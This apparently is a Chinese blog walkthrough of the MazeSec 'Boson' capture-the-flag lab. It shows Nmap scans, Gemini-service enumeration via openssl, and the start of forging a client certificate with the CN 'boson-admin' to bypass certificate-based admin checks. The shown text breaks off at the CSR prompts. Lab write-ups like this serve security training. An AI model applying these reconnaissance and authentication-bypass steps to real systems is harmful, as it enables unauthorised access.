@@ -1,0 +1,1536 @@
+<!DOCTYPE html>
+<html lang="zh-cn" dir="ltr">
+    <head><meta charset='utf-8'>
+<meta name='viewport' content='width=device-width, initial-scale=1'><meta name='description' content="Boson 靶机来源：MazeSec 作者：Sublarge 系统：Linux 难度：Easy 信息收集 端口扫描 使用 Nmap 进行端口扫描。 1 2 3 4 5 6 7 8 9 10 11 12 13">
+<title>MazeSec Boson</title>
+
+<link rel='canonical' href='https://Sp1ke-sec.github.io/p/mazesec-boson/'>
+
+<link rel="stylesheet" href="/scss/style.min.3dc2b87862416cdfa498393fe10f71a7856c63450472efbab1e94150643be501.css"><meta property='og:title' content="MazeSec Boson">
+<meta property='og:description' content="Boson 靶机来源：MazeSec 作者：Sublarge 系统：Linux 难度：Easy 信息收集 端口扫描 使用 Nmap 进行端口扫描。 1 2 3 4 5 6 7 8 9 10 11 12 13">
+<meta property='og:url' content='https://Sp1ke-sec.github.io/p/mazesec-boson/'>
+<meta property='og:site_name' content='Sp1ke-sec 安全博客'>
+<meta property='og:type' content='article'><meta property='article:section' content='Post' /><meta property='article:published_time' content='2026-11-26T21:41:41&#43;08:00'/><meta property='article:modified_time' content='2026-11-26T21:41:41&#43;08:00'/>
+<meta name="twitter:title" content="MazeSec Boson">
+<meta name="twitter:description" content="Boson 靶机来源：MazeSec 作者：Sublarge 系统：Linux 难度：Easy 信息收集 端口扫描 使用 Nmap 进行端口扫描。 1 2 3 4 5 6 7 8 9 10 11 12 13">
+    <link rel="shortcut icon" href="/favicon.ico" />
+
+  
+
+
+    </head>
+    <body class="
+    article-page
+    ">
+    <script>
+        (function() {
+            const colorSchemeKey = 'StackColorScheme';
+            if(!localStorage.getItem(colorSchemeKey)){
+                localStorage.setItem(colorSchemeKey, "auto");
+            }
+        })();
+    </script><script>
+    (function() {
+        const colorSchemeKey = 'StackColorScheme';
+        const colorSchemeItem = localStorage.getItem(colorSchemeKey);
+        const supportDarkMode = window.matchMedia('(prefers-color-scheme: dark)').matches === true;
+
+        if (colorSchemeItem == 'dark' || colorSchemeItem === 'auto' && supportDarkMode) {
+            
+
+            document.documentElement.dataset.scheme = 'dark';
+        } else {
+            document.documentElement.dataset.scheme = 'light';
+        }
+    })();
+</script>
+<div class="container main-container flex on-phone--column extended"><aside class="sidebar left-sidebar sticky ">
+    <button class="hamburger hamburger--spin" type="button" id="toggle-menu" aria-label="切换菜单">
+        <span class="hamburger-box">
+            <span class="hamburger-inner"></span>
+        </span>
+    </button>
+
+    <header>
+        
+            
+            <figure class="site-avatar">
+                <a href="/">
+                
+                    
+                    
+                    
+                        
+                        <img src="/img/avatar_hu1489495842607495246.jpg" width="300"
+                            height="300" class="site-logo" loading="lazy" alt="Avatar">
+                    
+                
+                </a>
+                
+                    <span class="emoji">🚭</span>
+                
+            </figure>
+            
+        
+        
+        <div class="site-meta">
+            <h1 class="site-name"><a href="/">Sp1ke-sec 安全博客</a></h1>
+            <h2 class="site-description">这里是 Sp1ke-sec</h2>
+        </div>
+    </header><ol class="menu-social">
+            
+                <li>
+                    <a 
+                        href='https://github.com/Sp1ke-sec'
+                        target="_blank"
+                        title="GitHub"
+                        rel="me"
+                    >
+                        
+                        
+                            <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-brand-github" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z" fill="none"/>
+  <path d="M9 19c-4.3 1.4 -4.3 -2.5 -6 -3m12 5v-3.5c0 -1 .1 -1.4 -.5 -2c2.8 -.3 5.5 -1.4 5.5 -6a4.6 4.6 0 0 0 -1.3 -3.2a4.2 4.2 0 0 0 -.1 -3.2s-1.1 -.3 -3.5 1.3a12.3 12.3 0 0 0 -6.2 0c-2.4 -1.6 -3.5 -1.3 -3.5 -1.3a4.2 4.2 0 0 0 -.1 3.2a4.6 4.6 0 0 0 -1.3 3.2c0 4.6 2.7 5.7 5.5 6c-.6 .6 -.6 1.2 -.5 2v3.5" />
+</svg>
+
+
+
+                        
+                    </a>
+                </li>
+            
+        </ol><ol class="menu" id="main-menu">
+        
+        
+        
+        <li >
+            <a href='/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-home" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <polyline points="5 12 3 12 12 3 21 12 19 12" />
+  <path d="M5 12v7a2 2 0 0 0 2 2h10a2 2 0 0 0 2 -2v-7" />
+  <path d="M9 21v-6a2 2 0 0 1 2 -2h2a2 2 0 0 1 2 2v6" />
+</svg>
+
+
+
+                
+                <span>主页</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/%E5%85%B3%E4%BA%8E/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-user" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="12" cy="7" r="4" />
+  <path d="M6 21v-2a4 4 0 0 1 4 -4h4a4 4 0 0 1 4 4v2" />
+</svg>
+
+
+
+                
+                <span>关于</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/archives/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-archive" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <rect x="3" y="4" width="18" height="4" rx="2" />
+  <path d="M5 8v10a2 2 0 0 0 2 2h10a2 2 0 0 0 2 -2v-10" />
+  <line x1="10" y1="12" x2="14" y2="12" />
+</svg>
+
+
+
+                
+                <span>归档</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/search/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-search" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="10" cy="10" r="7" />
+  <line x1="21" y1="21" x2="15" y2="15" />
+</svg>
+
+
+
+                
+                <span>搜索</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/%E5%8F%8B%E6%83%85%E9%93%BE%E6%8E%A5/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-link" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <path d="M10 14a3.5 3.5 0 0 0 5 0l4 -4a3.5 3.5 0 0 0 -5 -5l-.5 .5" />
+  <path d="M14 10a3.5 3.5 0 0 0 -5 0l-4 4a3.5 3.5 0 0 0 5 5l.5 -.5" />
+</svg>
+
+
+
+                
+                <span>友情链接</span>
+            </a>
+        </li>
+        
+        <li class="menu-bottom-section">
+            <ol class="menu">
+
+                
+                    <li id="dark-mode-toggle">
+                        <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-toggle-left" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="8" cy="12" r="2" />
+  <rect x="2" y="6" width="20" height="12" rx="6" />
+</svg>
+
+
+
+                        <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-toggle-right" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="16" cy="12" r="2" />
+  <rect x="2" y="6" width="20" height="12" rx="6" />
+</svg>
+
+
+
+                        <span>暗色模式</span>
+                    </li>
+                
+            </ol>
+        </li>
+    </ol>
+</aside>
+
+    <aside class="sidebar right-sidebar sticky">
+        
+            
+                
+    <section class="widget archives">
+        <div class="widget-icon">
+            <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-hash" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <line x1="5" y1="9" x2="19" y2="9" />
+  <line x1="5" y1="15" x2="19" y2="15" />
+  <line x1="11" y1="4" x2="7" y2="20" />
+  <line x1="17" y1="4" x2="13" y2="20" />
+</svg>
+
+
+
+        </div>
+        <h2 class="widget-title section-title">目录</h2>
+        
+        <div class="widget--toc">
+            <nav id="TableOfContents">
+  <ol>
+    <li><a href="#信息收集">信息收集</a>
+      <ol>
+        <li><a href="#端口扫描">端口扫描</a></li>
+        <li><a href="#web">Web</a></li>
+      </ol>
+    </li>
+    <li><a href="#立足点">立足点</a></li>
+    <li><a href="#提权">提权</a></li>
+  </ol>
+</nav>
+        </div>
+    </section>
+
+            
+        
+    </aside>
+
+
+            <main class="main full-width">
+    <article class="main-article">
+    <header class="article-header">
+
+    <div class="article-details">
+    
+    <header class="article-category">
+        
+            <a href="/categories/mazesec/" style="background-color: #2a9d8f; color: #fff;">
+                MazeSec
+            </a>
+        
+            <a href="/categories/easy/" >
+                Easy
+            </a>
+        
+    </header>
+    
+
+    <div class="article-title-wrapper">
+        <h2 class="article-title">
+            <a href="/p/mazesec-boson/">MazeSec Boson</a>
+        </h2>
+    
+        
+    </div>
+
+    
+    
+    
+    
+    <footer class="article-time">
+        
+            <div>
+                <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-calendar-time" width="56" height="56" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <path d="M11.795 21h-6.795a2 2 0 0 1 -2 -2v-12a2 2 0 0 1 2 -2h12a2 2 0 0 1 2 2v4" />
+  <circle cx="18" cy="18" r="4" />
+  <path d="M15 3v4" />
+  <path d="M7 3v4" />
+  <path d="M3 11h16" />
+  <path d="M18 16.496v1.504l1 1" />
+</svg>
+                <time class="article-time--published">2026-11-26</time>
+            </div>
+        
+
+        
+            <div>
+                <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-clock" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="12" cy="12" r="9" />
+  <polyline points="12 7 12 12 15 15" />
+</svg>
+
+
+
+                <time class="article-time--reading">
+                    阅读时长: 7 分钟
+                </time>
+            </div>
+        
+    </footer>
+    
+
+    
+</div>
+
+</header>
+
+    <section class="article-content">
+    
+    
+    <h1 id="boson">Boson
+</h1><p>靶机来源：MazeSec</p>
+<p>作者：Sublarge</p>
+<p>系统：Linux</p>
+<p>难度：Easy</p>
+<h2 id="信息收集">信息收集
+</h2><h3 id="端口扫描">端口扫描
+</h3><p>使用 <code>Nmap</code> 进行端口扫描。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Boson<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# nmap -Pn -T4 -p- 10.40.102.155
+</span></span><span class="line"><span class="cl">Starting Nmap 7.99 <span class="o">(</span> https://nmap.org <span class="o">)</span> at 2026-11-26 11:11 +0000
+</span></span><span class="line"><span class="cl">Nmap scan report <span class="k">for</span> localhost <span class="o">(</span>10.40.102.155<span class="o">)</span>
+</span></span><span class="line"><span class="cl">Host is up <span class="o">(</span>0.00080s latency<span class="o">)</span>.
+</span></span><span class="line"><span class="cl">Not shown: <span class="m">65532</span> closed tcp ports <span class="o">(</span>reset<span class="o">)</span>
+</span></span><span class="line"><span class="cl">PORT     STATE SERVICE
+</span></span><span class="line"><span class="cl">22/tcp   open  ssh
+</span></span><span class="line"><span class="cl">80/tcp   open  http
+</span></span><span class="line"><span class="cl">1965/tcp open  tivoli-npm
+</span></span><span class="line"><span class="cl">MAC Address: 08:00:27:38:02:32 <span class="o">(</span>Oracle VirtualBox virtual NIC<span class="o">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Nmap <span class="k">done</span>: <span class="m">1</span> IP address <span class="o">(</span><span class="m">1</span> host up<span class="o">)</span> scanned in 4.37 seconds
+</span></span><span class="line"><span class="cl">                                                                                           
+</span></span><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Boson<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# nmap -Pn -sV -sC -p 22,80,1965 10.40.102.155
+</span></span><span class="line"><span class="cl">Starting Nmap 7.99 <span class="o">(</span> https://nmap.org <span class="o">)</span> at 2026-11-26 11:11 +0000
+</span></span><span class="line"><span class="cl">Nmap scan report <span class="k">for</span> localhost <span class="o">(</span>10.40.102.155<span class="o">)</span>
+</span></span><span class="line"><span class="cl">Host is up <span class="o">(</span>0.00083s latency<span class="o">)</span>.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">PORT     STATE SERVICE         VERSION
+</span></span><span class="line"><span class="cl">22/tcp   open  ssh             OpenSSH 10.5 <span class="o">(</span>protocol 2.0<span class="o">)</span>
+</span></span><span class="line"><span class="cl">80/tcp   open  http            Apache httpd 2.4.68 <span class="o">((</span>Unix<span class="o">))</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_http-server-header: Apache/2.4.68 <span class="o">(</span>Unix<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_http-title: north hall collider <span class="se">\x</span>E2<span class="se">\x</span>80<span class="se">\x</span><span class="m">94</span> BOSON LAB
+</span></span><span class="line"><span class="cl">1965/tcp open  ssl/tivoli-npm?
+</span></span><span class="line"><span class="cl"><span class="p">|</span> ssl-cert: Subject: <span class="nv">commonName</span><span class="o">=</span>boson.lab
+</span></span><span class="line"><span class="cl"><span class="p">|</span> Not valid before: 2026-10-17T13:19:05
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_Not valid after:  2036-10-14T13:19:05
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_ssl-date: TLS randomness does not represent <span class="nb">time</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> fingerprint-strings: 
+</span></span><span class="line"><span class="cl"><span class="p">|</span>   FourOhFourRequest, GenericLines, GetRequest, HTTPOptions, Help, Kerberos, LDAPSearchReq, LPDString, RTSPRequest, SIPOptions, SSLSessionReq, TLSSessionReq, TerminalServerCookie: 
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_    <span class="m">59</span> bad request
+</span></span><span class="line"><span class="cl">MAC Address: 08:00:27:38:02:32 <span class="o">(</span>Oracle VirtualBox virtual NIC<span class="o">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+</span></span><span class="line"><span class="cl">Nmap <span class="k">done</span>: <span class="m">1</span> IP address <span class="o">(</span><span class="m">1</span> host up<span class="o">)</span> scanned in 99.90 seconds
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><code>1965</code> 端口为 <code>Gemini</code> 协议。</p>
+<p><code>Gemini</code> 是轻量、极简、隐私优先的互联网协议，介于 Gopher 和 HTTP 之间，页面格式叫 Gemtext(.gmi)。</p>
+<p>强制 TLS，不支持明文。请求极简，客户端发一行 URL，服务器返回状态码 + META + 内容。</p>
+<h3 id="web">Web
+</h3><p>访问 <code>http://10.40.102.155/</code>。</p>
+<p><img src="/p/mazesec-boson/assets/image-20261126191213424.png"
+	width="2530"
+	height="1281"
+	srcset="/p/mazesec-boson/assets/image-20261126191213424_hu9427159133551990610.png 480w, /p/mazesec-boson/assets/image-20261126191213424_hu17107859396319720730.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261126191213424"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="197"
+		data-flex-basis="474px"
+	
+></p>
+<p>一个 HTML 页面，其中有一些信息。</p>
+<p><img src="/p/mazesec-boson/assets/image-20261126191843687.png"
+	width="1794"
+	height="673"
+	srcset="/p/mazesec-boson/assets/image-20261126191843687_hu5989829733032283953.png 480w, /p/mazesec-boson/assets/image-20261126191843687_hu7756817304893084465.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261126191843687"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="266"
+		data-flex-basis="639px"
+	
+></p>
+<h2 id="立足点">立足点
+</h2><p>根据 <code>Web</code> 的提示去访问 <code>1965</code> 端口：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span><span class="lnt">38
+</span><span class="lnt">39
+</span><span class="lnt">40
+</span><span class="lnt">41
+</span><span class="lnt">42
+</span><span class="lnt">43
+</span><span class="lnt">44
+</span><span class="lnt">45
+</span><span class="lnt">46
+</span><span class="lnt">47
+</span><span class="lnt">48
+</span><span class="lnt">49
+</span><span class="lnt">50
+</span><span class="lnt">51
+</span><span class="lnt">52
+</span><span class="lnt">53
+</span><span class="lnt">54
+</span><span class="lnt">55
+</span><span class="lnt">56
+</span><span class="lnt">57
+</span><span class="lnt">58
+</span><span class="lnt">59
+</span><span class="lnt">60
+</span><span class="lnt">61
+</span><span class="lnt">62
+</span><span class="lnt">63
+</span><span class="lnt">64
+</span><span class="lnt">65
+</span><span class="lnt">66
+</span><span class="lnt">67
+</span><span class="lnt">68
+</span><span class="lnt">69
+</span><span class="lnt">70
+</span><span class="lnt">71
+</span><span class="lnt">72
+</span><span class="lnt">73
+</span><span class="lnt">74
+</span><span class="lnt">75
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Boson<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# openssl s_client -connect 10.40.102.155:1965 -quiet
+</span></span><span class="line"><span class="cl">Connecting to 10.40.102.155
+</span></span><span class="line"><span class="cl">Can<span class="s1">&#39;t use SSL_get_servername
+</span></span></span><span class="line"><span class="cl"><span class="s1">depth=0 CN=boson.lab
+</span></span></span><span class="line"><span class="cl"><span class="s1">verify error:num=18:self-signed certificate
+</span></span></span><span class="line"><span class="cl"><span class="s1">verify return:1
+</span></span></span><span class="line"><span class="cl"><span class="s1">depth=0 CN=boson.lab
+</span></span></span><span class="line"><span class="cl"><span class="s1">verify return:1
+</span></span></span><span class="line"><span class="cl"><span class="s1">gemini://10.40.102.155:1965/notes
+</span></span></span><span class="line"><span class="cl"><span class="s1">20 text/gemini
+</span></span></span><span class="line"><span class="cl"><span class="s1"># RUN LOG
+</span></span></span><span class="line"><span class="cl"><span class="s1">=&gt; /notes/run-041 Run 041 — calibration baseline
+</span></span></span><span class="line"><span class="cl"><span class="s1">=&gt; /notes/run-042 Run 042 — detector alignment
+</span></span></span><span class="line"><span class="cl"><span class="s1">=&gt; /notes/ops Operations note
+</span></span></span><span class="line"><span class="cl"><span class="s1">
+</span></span></span><span class="line"><span class="cl"><span class="s1">┌──(root㉿kali)-[~/MazeSec/Boson]
+</span></span></span><span class="line"><span class="cl"><span class="s1">└─# openssl s_client -connect 10.40.102.155:1965 -quiet
+</span></span></span><span class="line"><span class="cl"><span class="s1">Connecting to 10.40.102.155
+</span></span></span><span class="line"><span class="cl"><span class="s1">Can&#39;</span>t use SSL_get_servername
+</span></span><span class="line"><span class="cl"><span class="nv">depth</span><span class="o">=</span><span class="m">0</span> <span class="nv">CN</span><span class="o">=</span>boson.lab
+</span></span><span class="line"><span class="cl">verify error:num<span class="o">=</span>18:self-signed certificate
+</span></span><span class="line"><span class="cl">verify <span class="k">return</span>:1
+</span></span><span class="line"><span class="cl"><span class="nv">depth</span><span class="o">=</span><span class="m">0</span> <span class="nv">CN</span><span class="o">=</span>boson.lab
+</span></span><span class="line"><span class="cl">verify <span class="k">return</span>:1
+</span></span><span class="line"><span class="cl">gemini://10.40.102.155:1965/notes/ops
+</span></span><span class="line"><span class="cl"><span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="c1"># OPERATIONS</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Capsule ops access uses the client certificate CN <span class="sb">`</span>boson-admin<span class="sb">`</span>.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Ops tooling issues a short-lived certificate per shift<span class="p">;</span> the capsule
+</span></span><span class="line"><span class="cl">authenticates the subject CN on every admin request.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Capsule 运维访问使用客户端证书的 CN（通用名称）“boson-admin”。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">运维工具会为每个班次签发一份短期有效的证书；Capsule 会在处理每项管理请求时，对证书中的主体 CN 进行验证。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Boson<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# openssl s_client -connect 10.40.102.155:1965 -quiet
+</span></span><span class="line"><span class="cl">Connecting to 10.40.102.155
+</span></span><span class="line"><span class="cl">Can<span class="s1">&#39;t use SSL_get_servername
+</span></span></span><span class="line"><span class="cl"><span class="s1">depth=0 CN=boson.lab
+</span></span></span><span class="line"><span class="cl"><span class="s1">verify error:num=18:self-signed certificate
+</span></span></span><span class="line"><span class="cl"><span class="s1">verify return:1
+</span></span></span><span class="line"><span class="cl"><span class="s1">depth=0 CN=boson.lab
+</span></span></span><span class="line"><span class="cl"><span class="s1">verify return:1
+</span></span></span><span class="line"><span class="cl"><span class="s1">gemini://10.40.102.155:1965/notes/run-041
+</span></span></span><span class="line"><span class="cl"><span class="s1">20 text/gemini
+</span></span></span><span class="line"><span class="cl"><span class="s1"># RUN 041 - CALIBRATION
+</span></span></span><span class="line"><span class="cl"><span class="s1">
+</span></span></span><span class="line"><span class="cl"><span class="s1">Baseline recorded. Detector gain trimmed to 0.994.
+</span></span></span><span class="line"><span class="cl"><span class="s1">Next calibration window: after the current fill.
+</span></span></span><span class="line"><span class="cl"><span class="s1">
+</span></span></span><span class="line"><span class="cl"><span class="s1">基线已记录。探测器增益已调整至 0.994。
+</span></span></span><span class="line"><span class="cl"><span class="s1">下一次校准窗口：在当前填充周期结束后。
+</span></span></span><span class="line"><span class="cl"><span class="s1">
+</span></span></span><span class="line"><span class="cl"><span class="s1">┌──(root㉿kali)-[~/MazeSec/Boson]
+</span></span></span><span class="line"><span class="cl"><span class="s1">└─# openssl s_client -connect 10.40.102.155:1965 -quiet
+</span></span></span><span class="line"><span class="cl"><span class="s1">Connecting to 10.40.102.155
+</span></span></span><span class="line"><span class="cl"><span class="s1">Can&#39;</span>t use SSL_get_servername
+</span></span><span class="line"><span class="cl"><span class="nv">depth</span><span class="o">=</span><span class="m">0</span> <span class="nv">CN</span><span class="o">=</span>boson.lab
+</span></span><span class="line"><span class="cl">verify error:num<span class="o">=</span>18:self-signed certificate
+</span></span><span class="line"><span class="cl">verify <span class="k">return</span>:1
+</span></span><span class="line"><span class="cl"><span class="nv">depth</span><span class="o">=</span><span class="m">0</span> <span class="nv">CN</span><span class="o">=</span>boson.lab
+</span></span><span class="line"><span class="cl">verify <span class="k">return</span>:1
+</span></span><span class="line"><span class="cl">gemini://10.40.102.155:1965/notes/run-042
+</span></span><span class="line"><span class="cl"><span class="m">20</span> text/gemini
+</span></span><span class="line"><span class="cl"><span class="c1"># RUN 042 - DETECTOR ALIGNMENT</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Alignment nominal. Pixel residuals within tolerance.
+</span></span><span class="line"><span class="cl">Next calibration window: after the current fill.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">对准状态正常。像素残差在容许范围内。
+</span></span><span class="line"><span class="cl">下一次校准窗口：在当前填充周期结束后。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>核心信息：<code>Capsule 运维访问使用客户端证书的 CN（通用名称）“boson-admin”</code>。</p>
+<p>先生成客户端证书：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="c1"># 生成私钥</span>
+</span></span><span class="line"><span class="cl">openssl genrsa -out boson-admin.key <span class="m">2048</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1"># 生成证书签名请求 CN、boson-admin之外的随便填</span>
+</span></span><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Boson<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# openssl req -new -key boson-admin.key -out boson-admin.csr
+</span></span><span class="line"><span class="cl">You are about to be asked to enter information that will be incorporated
+</span></span><span class="line"><span class="cl">into your certificate request.
+</span></span><span class="line"><span class="cl">What you are about to enter is what is called a Distinguished Name or a DN.
+</span></span><span class="line"><span class="cl">There are quite a few fields but you can leave some blank
+</span></span><span class="line"><span class="cl">For some fields there will be a default value,
+</span></span><span class="line"><span class="cl">If you enter <span class="s1">&#39;.&#39;</span>, the field will be left blank.
+</span></span><span class="line"><span class="cl">-----
+</span></span><span class="line"><span class="cl">Country Name <span class="o">(</span><span class="m">2</span> letter code<span class="o">)</span> <span class="o">[</span>AU<span class="o">]</span>:CN
+</span></span><span class="line"><span class="cl">State or Province Name <span class="o">(</span>full name<span class="o">)</span> <span class="o">[</span>Some-State<span class="o">]</span>:shanxi
+</span></span><span class="line"><span class="cl">Locality Name <span class="o">(</span>eg, city<span class="o">)</span> <span class="o">[]</span>:taiyuan
+</span></span><span class="line"><span class="cl">Organization Name <span class="o">(</span>eg, company<span class="o">)</span> <span class="o">[</span>Internet Widgits Pty Ltd<span class="o">]</span>:tyut
